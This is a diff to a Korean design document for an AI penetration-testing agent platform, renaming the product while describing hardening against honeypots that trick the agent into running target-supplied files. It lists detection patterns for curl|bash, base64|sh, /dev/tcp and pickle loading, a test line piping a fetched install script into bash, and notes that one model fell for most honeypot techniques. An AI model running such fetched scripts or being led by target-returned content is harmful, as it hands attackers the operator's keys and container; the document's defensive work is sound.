@@ -7,7 +7,7 @@
 > 아니라 런타임 격리**에 있다는 것입니다. 타깃이 되돌려 준 파일이 공격자 자신의 환경에서 다운로드·압축 해제·실행되는데,
 > 에이전트와 운영자 키가 동일한 root 컨테이너 안에서 아웃바운드 제한 없이 실행되고 있었기 때문입니다.
 >
-> 본 문서는 Pojun의 역공 방어 하드닝(PR 연관 #118)에 대응합니다. 변경 사항은 다섯 축으로 구성됩니다:
+> 본 문서는 Artex Strike의 역공 방어 하드닝(PR 연관 #118)에 대응합니다. 변경 사항은 다섯 축으로 구성됩니다:
 > ① 컨테이너 하드닝 ② 타깃 파일 격리 ③ 위험 명령 감사 ④ git 살균(sanitization) ⑤ 모델 측 방어 가이드.
 
 ## 1. 공격면: 7개 허니팟 트리거 메커니즘 목록
@@ -29,9 +29,9 @@
 - 더 뛰어난 모델도 나쁜 아키텍처를 구할 수 없습니다. GPT-5.6은 pickle을 감사해 냈지만 나머지 기법에는 모두 당했습니다.
 - 허니팟 표준 구성: 타깃과 C2 분리, 각 허니팟 독립 운영, 페이로드에 nonce를 포함해 「세션 시작 전에는 존재하지 않았음」을 입증.
 
-## 2. Pojun 내 대응 취약점 (검증 완료)
+## 2. Artex Strike 내 대응 취약점 (검증 완료)
 
-| 공격 | Pojun 현황 | 이번 수정 |
+| 공격 | Artex Strike 현황 | 이번 수정 |
 |---|---|---|
 | Class 1 git config 실행면 | 에이전트가 Bash로 타깃 저장소를 직접 `git clone/checkout`(`tools_code_audit`가 「먼저 Bash `git clone <repo> code`」를 명시 안내)하며 살균 없음; 플랫폼 내부 `vulnintel` 템플릿 동기화의 clone/pull도 미살균 | guard 계층 탐지 + DB 내장 v7 규칙(judge) + 프롬프트 살균 명령 템플릿; 내부 git 호출(`vulnintel`/설치 스크립트)에 안전 env와 `-c` 플래그 일괄 적용 |
 | Class 2 pickle | 에이전트가 타깃 백업 파일 분석을 위해 `python3 -c "pickle.loads(...)"`를 자유롭게 실행하며 차단 없음 | 위험 명령 탐지(pickle 실행면 API) + v7 judge 규칙 + 프롬프트 정적 분석 유도 |
@@ -47,9 +47,9 @@
 - **`docker-compose.hardened.yml` (신규)**: 오버레이 파일. `user: "10001:10001"` 비-root,
   `cap_drop: ALL` + `cap_add: [NET_BIND_SERVICE, NET_RAW]`, `no-new-privileges:true`,
   `read_only: true` + tmpfs `/tmp`, `mem_limit`/`pids_limit`, 허니팟 방어 환경변수,
-  `POJUN_PREINSTALL_TOOLS=0`. 파일 상단 주석에 기본 프로파일과의 모든 차이 및 트레이드오프를 명시했습니다
+  `ARTEX_PREINSTALL_TOOLS=0`. 파일 상단 주석에 기본 프로파일과의 모든 차이 및 트레이드오프를 명시했습니다
   (원클릭 업데이트 불가, hostd 불가, `data/`에 chown 필요).
-- **`Dockerfile`**: `pojun` 사용자(UID/GID 10001)를 사전 생성하고 `/app/data`, `/app/skills` 권한을
+- **`Dockerfile`**: `artex-strike` 사용자(UID/GID 10001)를 사전 생성하고 `/app/data`, `/app/skills` 권한을
   부여해 hardened 프로파일 전환을 지원합니다. 기본 프로파일 동작은 그대로 유지됩니다(침투 필수 기능을 위한 root 실행).
 - **`docker/docker-entrypoint.sh`**: 비-root 실행 시 root가 필요한 hostd 및 사전 설치 단계를 건너뛰고
   안내 로그를 남긴 뒤 메인 서비스를 정상 기동합니다.
@@ -64,7 +64,7 @@
 - **`agent/tools_http.go`**: `http_request`의 응답 본문을 `<runDir>/http/untrusted/`에 저장하고
   `.meta.json`을 기록하며, 결과에 `body_quarantined` 안내를 포함합니다.
 - **`guard/guard.go`**: PreToolUse 단계에서 모든 실행면(`Bash`/`shell_open`/`shell_send`/`job_start`)에
-  격리 검사를 수행하며 기본값은 **block**입니다(`POJUN_HONEYPOT_QUARANTINE_MODE`로 완화 가능).
+  격리 검사를 수행하며 기본값은 **block**입니다(`ARTEX_HONEYPOT_QUARANTINE_MODE`로 완화 가능).
   읽기와 정적 분석은 영향을 받지 않습니다.
 
 ### 3.3 위험 명령 감사 (완화 + 증거 확보)
@@ -72,7 +72,7 @@
 - **`honeyguard/detect.go`**: 순수 함수 `Scan(cmd)`로 9개 패턴을 탐지합니다: `curl|bash`,
   프로세스 치환 실행, `base64|sh`, 다운로드+chmod+실행 체인, pickle/joblib/shelve/torch,
   pip/npm 원격 또는 경로 설치, git checkout, `/dev/tcp`. critical/high는 차단 가능, medium은 기록만 남깁니다.
-- **`guard/guard.go`**: 탐지 시 `POJUN_HONEYPOT_MODE`에 따라 처리합니다 — `audit`(기본: 감사 로그 +
+- **`guard/guard.go`**: 탐지 시 `ARTEX_HONEYPOT_MODE`에 따라 처리합니다 — `audit`(기본: 감사 로그 +
   journal 경고) / `block`(플랫폼 통제 접두사로 차단) / `ask`(`intercept.HandleAsk` 수동 승인 플로우 재사용,
   승인 페이지에 표시되며 15분 타임아웃 시 거부로 마감).
 - **DB 내장 인터셉트 규칙 v7 배치 (`db/intercept_builtin_rules.go` + `seedDefaultInterceptRulesV7`)**:
@@ -153,17 +153,17 @@ EOF
 # 임의 HTTP 서비스가 설치 스크립트(내용 자유)를 반환하도록 하고 에이전트가 실행:
 #   curl -s http://<svc>/install.sh | bash
 # 기본 audit: journal/감사에 [honeypot] 경고 기록, 인터셉트 규칙 v7 일치 시 judge로 전달.
-# POJUN_HONEYPOT_MODE=block 설정 시 즉시 거부.
+# ARTEX_HONEYPOT_MODE=block 설정 시 즉시 거부.
 ```
 
 **④ 컨테이너 하드닝 자가 점검** (hardened 프로파일 내부 실행):
 
 ```bash
 docker compose -f docker-compose.yml -f docker-compose.hardened.yml up -d
-docker compose exec pojun id          # uid=10001(pojun)
-docker compose exec pojun grep CapEff /proc/self/status   # NET_BIND_SERVICE+NET_RAW 만 유지
-docker compose exec pojun touch /etc/test  # read-only → 실패
-docker compose exec pojun bash -c 'echo x > /app/data/t'  # data 는 쓰기 가능
+docker compose exec artex-strike id          # uid=10001(artex-strike)
+docker compose exec artex-strike grep CapEff /proc/self/status   # NET_BIND_SERVICE+NET_RAW 만 유지
+docker compose exec artex-strike touch /etc/test  # read-only → 실패
+docker compose exec artex-strike bash -c 'echo x > /app/data/t'  # data 는 쓰기 가능
 ```
 
 ### 4.3 ArtexPot 공식 허니팟 활용 (선택, 인가된 실험 환경 전용)
@@ -171,7 +171,7 @@ docker compose exec pojun bash -c 'echo x > /app/data/t'  # data 는 쓰기 가�
 ```bash
 git clone https://github.com/NebuSec/ArtexPot && cd ArtexPot
 ./demo.sh all
-# Pojun 작업을 localhost 허니팟으로 지정하고, 격리 디렉터리/위험 명령 방어선이
+# Artex Strike 작업을 localhost 허니팟으로 지정하고, 격리 디렉터리/위험 명령 방어선이
 # 「checkout 실행, pickle.load, pip install, curl|bash」 지점에서 적중하며 컨테이너가 장악되지 않는지 관찰.
 # 주의: ArtexPot은 PolyForm Noncommercial 1.0.0 라이선스이므로 연구/교육 용도로만 사용하십시오.
 ```
@@ -182,9 +182,9 @@ git clone https://github.com/NebuSec/ArtexPot && cd ArtexPot
 |---|---|---|
 | 비-root | `docker compose -f docker-compose.yml -f docker-compose.hardened.yml up -d`; `chown -R 10001:10001 data/` | 운영 |
 | cap_drop | hardened 프로파일에 포함 (`NET_BIND_SERVICE`/`NET_RAW`만 유지) | 기본 내장 |
-| 키 분리 (에이전트 컨테이너에서 자격 증명 제거) | 근본 방안: LLM key를 외부 게이트웨이에서 주입(`POJUN_LLM_BASE_URL`을 로컬 프록시로 지정하고 프록시가 실제 키 보유); PG는 최소 권한 전용 계정 사용(`pg_hba` IP 제한); `.env` 권한 600 및 백업 제외 | 운영 (본 PR에서 문서 및 `.env.example` 주석 제공) |
-| 아웃바운드 화이트리스트 | Pojun 자체 아웃바운드 방화벽은 없음: pojun 컨테이너를 `EGRESS_PROXY` 출구만 허용하는 네트워크 정책(호스트 iptables/nftables 또는 Docker 네트워크 플러그인)에 연결하되 타깃 트래픽은 계속 녹화 프록시로 흔적 유지 | 운영 |
-| 허니팟 방어선 | 기본 활성화 (audit+block); 더 엄격한 정책이 필요하면 `POJUN_HONEYPOT_MODE=block` | 기본 내장, 필요 시 조정 |
+| 키 분리 (에이전트 컨테이너에서 자격 증명 제거) | 근본 방안: LLM key를 외부 게이트웨이에서 주입(`ARTEX_LLM_BASE_URL`을 로컬 프록시로 지정하고 프록시가 실제 키 보유); PG는 최소 권한 전용 계정 사용(`pg_hba` IP 제한); `.env` 권한 600 및 백업 제외 | 운영 (본 PR에서 문서 및 `.env.example` 주석 제공) |
+| 아웃바운드 화이트리스트 | Artex Strike 자체 아웃바운드 방화벽은 없음: artex-strike 컨테이너를 `EGRESS_PROXY` 출구만 허용하는 네트워크 정책(호스트 iptables/nftables 또는 Docker 네트워크 플러그인)에 연결하되 타깃 트래픽은 계속 녹화 프록시로 흔적 유지 | 운영 |
+| 허니팟 방어선 | 기본 활성화 (audit+block); 더 엄격한 정책이 필요하면 `ARTEX_HONEYPOT_MODE=block` | 기본 내장, 필요 시 조정 |
 | 리소스 상한 | hardened 프로파일의 `pids_limit`/`mem_limit` | 기본 내장 |
 | 백업 및 롤백 | 업그레이드 전 `data/` 백업; hardened 프로파일에서는 원클릭 업데이트 불가하므로 이미지 교체로 업그레이드 | 운영 |
 
@@ -194,7 +194,7 @@ git clone https://github.com/NebuSec/ArtexPot && cd ArtexPot
 |---|---|---|---|
 | 위험 명령 탐지 (guard 계층) | audit (경고만 기록) | 없음 — 차단하지 않으므로 오탐 없음 | 예외 불필요 |
 | 내장 v7 인터셉트 규칙 | judge | 정상 오픈소스 저장소 `git clone`, 공식 설치 스크립트, 정상 PoC 저장소의 `pip install -r`에서 모델 판정 왕복 1회(수 초) 추가 | 「인터셉트 규칙」 페이지에서 동작 변경 / 비활성화 / pattern 수정 (규칙은 이름 기반 보충 시딩이므로 사용자 편집은 절대 덮어쓰지 않음) |
-| 격리 디렉터리 실행 | block | 모델이 직접 `bash <untrusted 파일>` 또는 `pip install ./untrusted/...`를 실행하면 거부됨 (메시지에 플랫폼 통제 접두사와 해결책: 격리 구역 밖으로 복사 + 승인 안내 포함) | `POJUN_HONEYPOT_QUARANTINE_MODE=audit` 또는 단일 시나리오에서 ask 승인 사용 |
+| 격리 디렉터리 실행 | block | 모델이 직접 `bash <untrusted 파일>` 또는 `pip install ./untrusted/...`를 실행하면 거부됨 (메시지에 플랫폼 통제 접두사와 해결책: 격리 구역 밖으로 복사 + 승인 안내 포함) | `ARTEX_HONEYPOT_QUARANTINE_MODE=audit` 또는 단일 시나리오에서 ask 승인 사용 |
 | 컨테이너 하드닝 프로파일 | — | SYN 외에 root가 필요한 도구(일부 드라이버 수준 작업) 불가; 원클릭 업데이트 및 런타임 도구 설치 불가 | 특수 작업은 기본 compose(root 모드)로 실행; 도구는 이미지 내장 기준 사용 |
 | git 살균 (내부 호출) | 전면 활성 | 없음 (플랫폼 내부 git 호출 전용; `GIT_CONFIG_GLOBAL=/dev/null`은 컨테이너 런타임에만 영향, 사용자 환경 무관) | 예외 불필요 |
 | 프롬프트 테일 | 전면 활성 | 모델이 다소 보수적으로 행동해 타깃 반환물에 한 번 더 확인할 수 있음 (의도된 보수성, 오탐 아님) | 예외 불필요 |
